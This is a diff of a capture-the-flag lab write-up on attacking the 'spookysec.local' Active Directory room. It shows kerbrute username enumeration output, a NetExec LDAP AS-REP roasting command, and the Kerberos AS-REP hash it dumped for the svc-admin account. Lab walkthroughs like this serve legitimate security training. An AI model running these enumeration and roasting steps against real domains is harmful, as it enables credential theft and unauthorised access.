@@ -92,13 +92,13 @@ $krb5asrep$18$svc-admin@SPOOKYSEC.LOCAL:4bf678c4696777547d01162903ee7c0c$7b4b719
 2026/12/28 11:03:13 >  [+] VALID USERNAME:       Paradox@spookysec.local
 
 ```
-**Note:** pass.txt and users.txt are provided by this room
+**Note:** pass.txt and users.txt are provided by this room. kerbrute pull out the hash can not be used, I tried the NetExec
 ### NetExec
 
 ```
-┌──(kali㉿kali)-[~]
-└─$ nxc smb $IP                                        
-SMB         10.48.128.14    445    ATTACKTIVEDIREC  [*] Windows 10 / Server 2019 Build 17763 x64 (name:ATTACKTIVEDIREC) (domain:spookysec.local) (signing:True) (SMBv1:None) (Null Auth:True)
+nxc ldap $IP  -u svc-admin  -p '' --asreproast  output.txt
+LDAP        10.48.128.14    389    ATTACKTIVEDIRECTORY [*] Windows 10 / Server 2019 Build 17763 (name:ATTACKTIVEDIRECTORY) (domain:spookysec.local) (signing:None) (channel binding:No TLS cert)                                                                                                                        
+LDAP        10.48.128.14    389    ATTACKTIVEDIRECTORY $krb5asrep$23$svc-admin@SPOOKYSEC.LOCAL:94aebdcd6cd273eb24410102f9b3dbaa$3dff122e0df8e53665c86cbba2cf91501eed397075835746028929f02ff316258862b6c4bdd47f62f37d45f0b5526391c454196284742eb910acca5797613e6b4c4d26651b2e9fa5f78dea79788287053171ddbb14ba55017695b9c4a9a381ebc92894766e00d0f3642427a8309fc4c04debe776bcd5bf7e1466d287b483c33d973ab54f9561dd7e85d05328a36a0566c9221d1bc52a02584c838f48abcfe4d3e057f1170d59b4d6d02b8155ce7ec788c6c62a9995b661f95fa118e3a33d38338660cf14b1264579694b13a11b9179d9d97ea32e73024fb9b03428ca8f628bf193f3cd7b56cb9d992e5f4d0da3f60b3e1b61
 ```
 
 ```
